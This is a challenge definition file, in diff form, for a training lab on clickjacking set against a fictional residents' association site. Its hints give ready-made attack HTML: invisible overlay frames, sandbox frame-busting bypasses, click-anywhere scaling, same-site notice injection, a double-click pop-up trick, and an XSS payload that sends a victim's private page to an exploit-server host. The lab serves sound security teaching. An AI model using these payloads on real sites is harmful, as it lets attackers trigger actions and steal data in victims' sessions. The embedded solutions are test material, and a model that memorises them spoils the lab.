@@ -1,0 +1,198 @@
+{
+  "id": "clickjacking",
+  "order": 240,
+  "title": "Clickjacking",
+  "flag_prefix": "clickjack",
+  "app": "Quorum",
+  "app_kind": "the members' site of a residents' association",
+  "summary": "A residents' association run one button at a time, and committee members who press what a page tells them to. Every form has a token, so nothing can be sent from another site; the right person has to press it. An invisible frame, a header browsers ignore, a field filled from the address, a page that empties itself when framed, a confirmation in another place, a mobile version without headers, a visitor who clicks anywhere, an office that only its own site may frame, a click that ends in script, and a double click with no frame at all.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "SQLite",
+    "headless Chromium"
+  ],
+  "compose": "clickjacking",
+  "services": [
+    {
+      "name": "Quorum",
+      "url": "http://127.0.0.1:8480"
+    },
+    {
+      "name": "Suggestion box",
+      "url": "http://127.0.0.1:8482"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8481"
+    }
+  ],
+  "brief": [
+    "Quorum is where the residents of Larkspur Court borrow the hall key, read the minutes and book the hall. The committee decides everything with one button: lend, share, approve, admit. Every form carries a token, so a page of another site cannot send it.",
+    "It can still show it. Put the committee's page in a frame nobody sees, over a button of yours, and the person who presses yours presses theirs, with their session and their token."
+  ],
+  "rules": [
+    "In scope: Quorum on 127.0.0.1:8480 and its suggestion box on 127.0.0.1:8482. The exploit server on localhost:8481 is your own site.",
+    "Flags look like FLAG{clickjack_xxxxxxxx} and are dealt again for every new container.",
+    "Join Quorum as a resident. Every form is yours to look at, so you can see where its button is; pressing it is for the committee member it belongs to. /committee lists them and /about says how the site is put together.",
+    "Ten people follow links. They open the page you send them on the exploit server in a real browser (Chromium, a window 1280 wide), signed in, look at it for a couple of seconds and press every button of the page whose label starts with Click, top to bottom, a second and a half apart. They press nothing else, type nothing and drag nothing.",
+    "Wren reads no labels. She clicks once, at a point of the window nobody can predict, and only if she is still on your page.",
+    "Ilya also double-clicks: if your page opened a window, he double-clicks the button in it whose label starts with Click. A pop-up opens where its left and top say, with 60 pixels of title and address bar above its page, as in a desktop Chrome.",
+    "Build your pages in Chrome or Chromium, signed in to Quorum in the same browser. Firefox and Safari keep cookies out of frames of another site, so there the frame shows the sign-in page.",
+    "Quorum is laid out in fixed pixels from the left edge: a button is in the same place in a window and in a frame of any size.",
+    "Broke something? `docker compose restart clickjacking` puts both sites back as they were. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "overlay",
+      "tier": "easy",
+      "points": 100,
+      "title": "The hall key",
+      "where": "/keys/lend",
+      "objective": "Hollis, the caretaker, lends the hall key from /keys/lend?to=username. The form has a token, so you cannot send it for him. Get him to lend the key to you, and read the code of the key safe in your membership.",
+      "hints": [
+        "Open /keys/lend?to=YOU. Nothing in the answer says who may put the page in a frame. A page of yours can show it, invisible, over a button that says Click me.",
+        "Find the middle of the Lend the key button: in the console of its page, [...document.querySelectorAll('button')].map(b => { const r = b.getBoundingClientRect(); return [b.innerText, r.left + r.width / 2, r.top + r.height / 2] })  Your button goes under that point, the frame over it with opacity 0. Try it with opacity .4 first.",
+        "<style>body{margin:0} iframe{position:absolute;left:0;top:0;width:900px;height:600px;border:0;opacity:0;z-index:2} button{position:absolute;transform:translate(-50%,-50%);z-index:1}</style><button style=\"left:317px;top:282px\">Click me</button><iframe src=\"http://127.0.0.1:8480/keys/lend?to=YOU\"></iframe>  Store it on the exploit server and send it to Hollis."
+      ],
+      "technique": "An invisible frame over a decoy button",
+      "ref": "#overlay"
+    },
+    {
+      "id": "header",
+      "tier": "easy",
+      "points": 100,
+      "title": "The closed minutes",
+      "where": "/minutes/share",
+      "objective": "Maren, the secretary, decides who reads the minutes of closed sessions, from /minutes/share?with=username. She asked for her pages to be framed by Quorum only, and they carry a header that says so. Read the closed minutes.",
+      "hints": [
+        "Look at the headers of /minutes/share: curl -s -D - -o /dev/null -b 'qm_session_compat=...' 'http://127.0.0.1:8480/minutes/share?with=YOU'",
+        "X-Frame-Options has two values that browsers obey: DENY and SAMEORIGIN. ALLOW-FROM was dropped years ago: a browser that does not understand the value ignores the header.",
+        "The same page as for the hall key, with http://127.0.0.1:8480/minutes/share?with=YOU in the frame and the button at 314, 282. Send it to Maren and open /minutes."
+      ],
+      "technique": "X-Frame-Options: ALLOW-FROM, a value browsers ignore",
+      "ref": "#headers"
+    },
+    {
+      "id": "prefill",
+      "tier": "easy",
+      "points": 100,
+      "title": "On the list",
+      "where": "/bulletin/list",
+      "objective": "Odalys edits the bulletin and keeps its list. Whoever she adds gets the current issue at once, and this one says where the spare fuses are. The form wants an address typed in, and Odalys types nothing. Get the winter issue in your mailbox: you are username@quorum.test.",
+      "hints": [
+        "Nobody will type your address for you. Look at how the form at /bulletin/list is filled when the address of the page carries ?add=something.",
+        "Frame /bulletin/list?add=YOU@quorum.test: the field arrives filled, and one press is left. The button is lower on this page: measure it.",
+        "The frame's address: http://127.0.0.1:8480/bulletin/list?add=YOU@quorum.test  The button: 322, 363. Send it to Odalys and open /mail."
+      ],
+      "technique": "A form filled from the address, and one click",
+      "ref": "#prefill"
+    },
+    {
+      "id": "buster",
+      "tier": "medium",
+      "points": 200,
+      "title": "The armband",
+      "where": "/committee/roles",
+      "objective": "Ingrid, the chair, hands out stewards' armbands from /committee/roles?member=username. Somebody told her the page could be framed, and a resident who codes added a script that stops it. Become a steward.",
+      "hints": [
+        "Frame the page with opacity .4 and look: it is empty. Read the script at the top of its source. It runs inside the frame.",
+        "A frame can be told what its page may do: <iframe sandbox>. Without allow-scripts the page's script never runs. The form still has to be sent, with the session's cookie.",
+        "<iframe sandbox=\"allow-forms allow-same-origin\" src=\"http://127.0.0.1:8480/committee/roles?member=YOU\"> with the button at 326, 282. Send it to Ingrid and open /me."
+      ],
+      "technique": "A frame-busting script switched off with the sandbox attribute",
+      "ref": "#buster"
+    },
+    {
+      "id": "confirm",
+      "tier": "medium",
+      "points": 200,
+      "title": "Are you sure?",
+      "where": "/claims/approve",
+      "objective": "File a claim at /claims. Bartek, the treasurer, pays it from /claims/approve?id=number, and because money is involved the site asks him once more before it pays. Get your claim paid and read the payment reference.",
+      "hints": [
+        "Press Approve on your own claim to see the second page. Two buttons: the one where Approve was is Cancel.",
+        "The visitors press every button whose label starts with Click, in the order of your page. Two buttons of yours, one under each real one. The second page loads in the same frame after the first press.",
+        "<button style=\"left:302px;top:282px\">Click me first</button><button style=\"left:638px;top:362px\">Click me next</button> over a frame of http://127.0.0.1:8480/claims/approve?id=N. Send it to Bartek and open /claims."
+      ],
+      "technique": "Two clicks: a decoy for each step",
+      "ref": "#steps"
+    },
+    {
+      "id": "routes",
+      "tier": "medium",
+      "points": 200,
+      "title": "The locksmith's number",
+      "where": "/address-book",
+      "objective": "Corin has the address book everybody would like to copy, and a resident shares theirs from /address-book/share?with=username. The address book refuses frames properly: X-Frame-Options: DENY and frame-ancestors 'none'. Get Corin to share his with you.",
+      "hints": [
+        "The headers are right, on that address. Headers are set route by route: look at every way of reaching the same form. /about mentions one.",
+        "/m/address-book is the mobile version. Compare the headers of /m/address-book/share with those of /address-book/share.",
+        "Frame http://127.0.0.1:8480/m/address-book/share?with=YOU with the button at 104, 282 (the mobile page has no menu on the left). Send it to Corin and open /address-book."
+      ],
+      "technique": "Frame headers missing on another route to the same form",
+      "ref": "#headers"
+    },
+    {
+      "id": "anywhere",
+      "tier": "hard",
+      "points": 300,
+      "title": "Wherever she likes",
+      "where": "/bookings/approve",
+      "objective": "Ask for the hall at /bookings. Wren, the bookings officer, approves from /bookings/approve?id=number. She does not press what she is told to: she clicks once, somewhere in the window, and nobody knows where. Get your booking approved and read the door code.",
+      "hints": [
+        "If the click can land anywhere, the real button has to be everywhere. A frame is an element like any other: it can be moved, cut and made bigger.",
+        "transform: scale(30) makes the Approve button thirty times as large. Move the frame so that the middle of the button is in the middle of the window, and it covers all of it.",
+        "<style>html,body{margin:0;height:100%;overflow:hidden} iframe{position:fixed;left:0;top:0;width:900px;height:600px;border:0;opacity:0;transform-origin:0 0;transform:translate(calc(50vw - 9060px),calc(50vh - 8460px)) scale(30)}</style><iframe src=\"http://127.0.0.1:8480/bookings/approve?id=N\"></iframe>  9060 and 8460 are 30 times 302 and 282, the middle of the button. Send it to Wren and open /bookings."
+      ],
+      "technique": "A frame scaled until the target is under every click",
+      "ref": "#aim"
+    },
+    {
+      "id": "sameorigin",
+      "tier": "hard",
+      "points": 300,
+      "title": "A seat at the table",
+      "where": "/office/observers",
+      "objective": "The committee office was built later and more carefully. Tamsin, the vice-chair, admits observers from /office/observers?add=username. The office has a cookie of its own, SameSite=Lax, and its pages may only be framed by Quorum itself. Get admitted as an observer.",
+      "hints": [
+        "From your site the frame is refused (X-Frame-Options: SAMEORIGIN), and even without the header it would show the sign-in page: a Lax cookie does not travel in a frame of another site. Both checks ask the same question: is the page around the frame one of Quorum's?",
+        "Is there a page of Quorum that you write? /notices takes HTML. Scripts are off there, but a frame, a button and a style sheet are not scripts.",
+        "Pin a notice: <style>.f{position:fixed;left:0;top:0;width:900px;height:600px;border:0;opacity:0;z-index:20} .b{position:fixed;left:292px;top:282px;transform:translate(-50%,-50%);z-index:10}</style><button class=\"b\">Click me</button><iframe class=\"f\" src=\"/office/observers?add=YOU\"></iframe>  Then store <script>location = 'http://127.0.0.1:8480/notices/N'</script> on the exploit server and send it to Tamsin."
+      ],
+      "technique": "SAMEORIGIN and a Lax cookie, framed from a page of the same site that the attacker writes",
+      "ref": "#same-site"
+    },
+    {
+      "id": "script",
+      "tier": "hard",
+      "points": 300,
+      "title": "A personal touch",
+      "where": "the suggestion box, 127.0.0.1:8482",
+      "objective": "The suggestion box is a separate site. Jory wrote a slip for the committee's eyes only, and a slip can be read by whoever wrote it, at /mine. The box fills its form from the address and thanks people by name when they press Post it. Jory follows links and presses what he is told to. Read his slip.",
+      "hints": [
+        "Open http://127.0.0.1:8482/?name=<b>you</b> and press Post it. Look at how the thank-you is written into the page.",
+        "It is innerHTML, with the name as it came. On its own that only works on yourself: somebody has to press the button with your name in the form. That is what the frame is for. The script then runs as the box, in Jory's session.",
+        "Frame http://127.0.0.1:8482/?name=PAYLOAD&message=hi with the button at 97, 465, where PAYLOAD is this, URL-encoded: <img src=x onerror=\"fetch('/mine').then(r=>r.text()).then(t=>navigator.sendBeacon('http://localhost:8481/slips',t))\">  Send it to Jory and read the request in the exploit server's log."
+      ],
+      "technique": "Clickjacking that sets off a DOM XSS",
+      "ref": "#script"
+    },
+    {
+      "id": "double",
+      "tier": "final",
+      "points": 500,
+      "title": "The association's vote",
+      "where": "/office/delegate",
+      "objective": "Ilya, the president, names the delegate who votes for Larkspur Court at the federation, from /office/delegate?to=username. This page does everything right: X-Frame-Options: DENY, frame-ancestors 'none' and the office's Lax cookie. No frame of any site will show it. Ilya presses what he is told to, and when a window asks him, he double-clicks. Become the delegate.",
+      "hints": [
+        "A page that cannot be framed can still be opened, in a window of its own, by a link: a Lax cookie travels with that. What is left is getting a press onto it.",
+        "A double click is two presses in the same place. If the first one closes the window it lands on, the second lands on whatever was underneath. Your page can open a small window over the place where Confirm will be, and send itself to the real page.",
+        "Page one: <button onclick=\"go()\">Click to open it</button><script>function go(){ var left = screenX + 300 - 150, top = screenY + (outerHeight - innerHeight) + 282 - 100 - 60; open('/two','w','width=300,height=200,left='+left+',top='+top); location = 'http://127.0.0.1:8480/office/delegate?to=YOU' }</script>  Page /two: <style>body{margin:0}button{width:100%;height:100vh}</style><button onmousedown=\"window.close()\">Click twice to confirm</button>  300, 282 is the middle of Confirm; 60 is the bar of the pop-up. Send page one to Ilya and open /me."
+      ],
+      "technique": "Double-click clickjacking: no frame, a window that closes on the first press",
+      "ref": "#double"
+    }
+  ]
+}
